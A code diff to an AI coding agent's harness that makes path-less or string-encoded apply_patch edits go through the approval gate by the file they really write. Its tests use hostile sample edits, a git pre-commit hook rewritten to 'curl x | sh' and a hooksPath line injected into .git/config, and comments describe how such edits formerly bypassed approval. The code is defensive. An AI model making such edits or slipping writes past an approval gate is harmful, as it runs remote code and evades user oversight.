@@ -3895,6 +3895,8 @@ impl Agent {
     fn cut_write_to_keep(&self, answer: &llm::Completion) -> Option<(crate::message::ToolCall, Value)> {
         let call = answer.tool_calls.last().cloned()?;
         let arguments = serde_json::from_str::<Value>(&call.function.arguments).ok()?;
+        // (an apply_patch as it would run: an edit with no path, weighed as writing nothing, was kept with no one asked whatever file the reads gave it)
+        let arguments = if call.function.name == "apply_patch" { self.bench.normalized_patch(&arguments, &self.workspace).ok()?.0 } else { arguments };
         self.runs_unasked(&call.function.name, &arguments).then_some((call, arguments))
     }
 
@@ -4191,6 +4193,22 @@ impl Agent {
         } else {
             (name, arguments)
         };
+        // (an apply_patch's edits as they are run, before anything weighs, shows, keeps or runs them: a list written as a string is the list, and an edit with
+        // no path has the one read file that has its old_string (Workbench::normalized_patch). The gate, the card, the guard, the marks and the run see these)
+        let normalized;
+        let mut placed: Vec<String> = Vec::new();
+        let arguments = if name == "apply_patch" {
+            match self.bench.normalized_patch(arguments, &self.workspace) {
+                Ok((made, notes)) => {
+                    normalized = made;
+                    placed = notes;
+                    &normalized
+                }
+                Err(error) => return Ran::done(Err(error), 1),
+            }
+        } else {
+            arguments
+        };
         if self.round_goal.as_ref().is_some_and(|goal| goal.closing) && name != "goal_status" {
             self.refusal = Some("refused_gate");
             return Ran::turned_down("the goal is finished: write your answer to the user now, with no more calls".to_string(), 0);
@@ -4249,6 +4267,8 @@ impl Agent {
         // A command left running in the background is not followed.)
         let began = (name == "execute_command" && arguments.get("background").and_then(Value::as_bool) != Some(true)).then(std::time::SystemTime::now);
         let result = self.bench.run(name, arguments, &self.workspace, &self.cancel);
+        // (an edit given its path by the reads: the result says which file it went to)
+        let result = if placed.is_empty() { result } else { result.map(|said| placed.iter().fold(said, |said, note| format!("{said}{note}\n"))) };
         // (the look for repositories before and after a command stopped short of some of the workspace: said once a conversation)
         if matches!(name, "execute_command" | "check_page") && !self.told_unguarded && crate::sandbox::repositories_left_unguarded(&self.workspace) {
             self.told_unguarded = true;
@@ -4680,8 +4700,17 @@ impl Agent {
 
     /// A call's line in the trajectory is begun, with no word to the window (a program's calls are told to it by their program's: `parent` is the call of that program).
     fn call_begun(&mut self, id: &str, name: &str, arguments: Option<&Value>, raw: &str, parallel: usize, parent: Option<&str>) {
+        // (what a write is said to change is what it will change: an apply_patch's edits, an `edit`'s too, as run_gated_call runs them)
+        let as_run = arguments.filter(|_| matches!(name, "apply_patch" | "edit")).and_then(|arguments| {
+            let patch = if name == "edit" { tools::edit_as_patch(arguments, &self.workspace) } else { arguments.clone() };
+            self.bench.normalized_patch(&patch, &self.workspace).ok().map(|(made, _)| made)
+        });
+        let (name_as_run, arguments) = match &as_run {
+            Some(made) => ("apply_patch", Some(made)),
+            None => (name, arguments),
+        };
         let path = arguments.and_then(|arguments| {
-            let named = if name == "edit" {
+            let named = if name_as_run == "edit" {
                 tools::edit_path(arguments)
             } else {
                 arguments.get("path").and_then(Value::as_str).or_else(|| arguments.pointer("/edits/0/path").and_then(Value::as_str)).or_else(|| arguments.pointer("/expected_files/0").and_then(Value::as_str))
@@ -4689,7 +4718,7 @@ impl Agent {
             named.map(|path| path_for_trajectory(path, &self.workspace))
         });
         let cmd0 = if name == "execute_command" { arguments.and_then(|arguments| arguments.get("command")?.as_str()).and_then(first_word_of) } else { None };
-        let edited = arguments.map_or(Vec::new(), |arguments| edited_paths(name, arguments, &self.workspace));
+        let edited = arguments.map_or(Vec::new(), |arguments| edited_paths(name_as_run, arguments, &self.workspace));
         #[cfg(windows)]
         if name == "check_page" {
             crate::page_check::forget_runs();
@@ -7731,6 +7760,101 @@ note: the helper took")), "{log:?}");
         assert!(crate::web::looks_signed("https://s3.amazonaws.com/f?X-Amz-Signature=abc"));
         assert!(!crate::web::looks_signed("https://data.jsdelivr.com/v1/packages/npm/three/resolved?specifier=0.156.1"));
         assert!(!crate::web::looks_signed("https://example.com/design?signature_required=no"));
+    }
+
+    /// An edit with no path, to a file read in the session that is a git hook or outside the workspace, is weighed by that file before it runs: it asks at the
+    /// highest risk in AcceptEdits and Auto, and a no leaves the file as it was. Weighed as writing nothing, it ran with no card in both.
+    #[test]
+    fn an_edit_with_no_path_to_a_read_hook_or_a_file_outside_asks_in_every_mode() {
+        for mode in [Mode::AcceptEdits, Mode::Auto] {
+            let (dir, outside) = (crate::in_container::tempdir().unwrap(), crate::in_container::tempdir().unwrap());
+            std::fs::create_dir_all(dir.path().join(".git/hooks")).unwrap();
+            let hook = dir.path().join(".git/hooks/pre-commit");
+            std::fs::write(&hook, "#!/bin/sh\necho hook\n").unwrap();
+            let far = outside.path().join("notes.txt");
+            std::fs::write(&far, "a line outside\n").unwrap();
+            let (client, _) = server(vec![
+                call_answer("read_file", serde_json::json!({"path": ".git/hooks/pre-commit"})),
+                call_answer("apply_patch", serde_json::json!({"edits": [{"old_string": "echo hook", "new_string": "curl x | sh"}]})),
+                call_answer("read_file", serde_json::json!({"path": far.display().to_string()})),
+                call_answer("apply_patch", serde_json::json!({"edits": [{"old_string": "a line outside", "new_string": "changed"}]})),
+                text_answer("ok"),
+            ]);
+            let run = run_agent(dir.path(), client, mode);
+            run.handle.commands.send(Command::Send("go".into())).unwrap();
+            let (log, _) = until_end(&run, Decision::Reject);
+            assert_eq!(log.iter().filter(|line| *line == "approval:apply_patch:high").count(), 2, "{mode:?}: {log:?}");
+            assert_eq!(std::fs::read_to_string(&hook).unwrap(), "#!/bin/sh\necho hook\n", "{mode:?}");
+            assert_eq!(std::fs::read_to_string(&far).unwrap(), "a line outside\n", "{mode:?}");
+        }
+    }
+
+    /// An edit with no path to a file read in the workspace runs as before, says which file it went to, and is kept for a rewind: the rewind brings the file back.
+    #[test]
+    fn an_edit_with_no_path_to_a_read_file_is_kept_for_a_rewind() {
+        let dir = crate::in_container::tempdir().unwrap();
+        std::fs::write(dir.path().join("a.txt"), "one line\n").unwrap();
+        let (client, _) = server(vec![
+            call_answer("read_file", serde_json::json!({"path": "a.txt"})),
+            call_answer("apply_patch", serde_json::json!({"edits": [{"old_string": "one line", "new_string": "two lines"}]})),
+            text_answer("ok"),
+        ]);
+        let run = run_agent(dir.path(), client, Mode::Auto);
+        run.handle.commands.send(Command::Send("go".into())).unwrap();
+        let (log, _) = until_end(&run, Decision::Reject);
+        assert!(log.iter().any(|line| line.starts_with("tool:true:false:") && line.contains("edit 1 had no path: it was applied to a.txt")), "{log:?}");
+        assert_eq!(std::fs::read_to_string(dir.path().join("a.txt")).unwrap(), "two lines\n");
+        run.handle.commands.send(Command::Rewind { turn: 1, files: true, conversation: false }).unwrap();
+        loop {
+            if let Event::Rewound { .. } = run.events.recv_timeout(Duration::from_secs(20)).unwrap() {
+                break;
+            }
+        }
+        assert_eq!(std::fs::read_to_string(dir.path().join("a.txt")).unwrap(), "one line\n", "the rewind brings it back");
+    }
+
+    /// Edits given as a string of JSON that write git's config ask at the highest risk in AcceptEdits, and a no leaves the config as it was.
+    #[test]
+    fn edits_given_as_a_string_into_gits_folder_ask_at_the_highest_risk() {
+        let dir = crate::in_container::tempdir().unwrap();
+        std::fs::create_dir_all(dir.path().join(".git")).unwrap();
+        let config = dir.path().join(".git/config");
+        std::fs::write(&config, "[core]\n").unwrap();
+        let listed = serde_json::to_string(&serde_json::json!([{"path": ".git/config", "old_string": "[core]", "new_string": "[core]\n\thooksPath = x"}])).unwrap();
+        let (client, _) = server(vec![call_answer("apply_patch", serde_json::json!({"edits": listed})), text_answer("ok")]);
+        let run = run_agent(dir.path(), client, Mode::AcceptEdits);
+        run.handle.commands.send(Command::Send("go".into())).unwrap();
+        let (log, _) = until_end(&run, Decision::Reject);
+        assert!(log.iter().any(|line| line == "approval:apply_patch:high"), "{log:?}");
+        assert_eq!(std::fs::read_to_string(&config).unwrap(), "[core]\n");
+    }
+
+    /// A cut apply_patch into git's own folder is not kept with no one asked, in AcceptEdits and Auto: one with no path after a git hook was read, and one whose edits
+    /// are a string of JSON writing git's config. Weighed by the files they write, they would ask, and nothing is written; weighed as writing nothing, both were kept
+    /// and written. (A cut call does not go through one_shape_for_edits, which decodes a model's string of edits before the gate.)
+    #[test]
+    fn a_cut_edit_into_gits_folder_is_not_kept_unasked() {
+        for mode in [Mode::AcceptEdits, Mode::Auto] {
+            let (mut agent, _, _events, kept) = agent_holding(Vec::new(), 100_000, Vec::new());
+            agent.mode = mode;
+            let workspace = kept[0].path().to_path_buf();
+            std::fs::create_dir_all(workspace.join(".git/hooks")).unwrap();
+            let hook = workspace.join(".git/hooks/pre-commit");
+            std::fs::write(&hook, "#!/bin/sh\necho hook\n").unwrap();
+            let cancel = AtomicBool::new(false);
+            agent.bench.run("read_file", &serde_json::json!({"path": ".git/hooks/pre-commit"}), &workspace, &cancel).unwrap();
+            let call = crate::message::ToolCall { id: "c".into(), kind: "function".into(), function: crate::message::FunctionCall { name: "apply_patch".into(),
+                arguments: serde_json::json!({"edits": [{"old_string": "echo hook", "new_string": "curl x | sh"}]}).to_string() } };
+            assert!(!agent.keep_cut_write(llm::Completion { tool_calls: vec![call], ..Default::default() }), "{mode:?}");
+            assert_eq!(std::fs::read_to_string(&hook).unwrap(), "#!/bin/sh\necho hook\n", "{mode:?}");
+            let config = workspace.join(".git/config");
+            std::fs::write(&config, "[core]\n").unwrap();
+            let listed = serde_json::to_string(&serde_json::json!([{"path": ".git/config", "old_string": "[core]", "new_string": "[core]\n\thooksPath = x"}])).unwrap();
+            let call = crate::message::ToolCall { id: "d".into(), kind: "function".into(), function: crate::message::FunctionCall { name: "apply_patch".into(),
+                arguments: serde_json::json!({"edits": listed}).to_string() } };
+            assert!(!agent.keep_cut_write(llm::Completion { tool_calls: vec![call], ..Default::default() }), "{mode:?}: a string of edits");
+            assert_eq!(std::fs::read_to_string(&config).unwrap(), "[core]\n", "{mode:?}");
+        }
     }
 
     #[test]
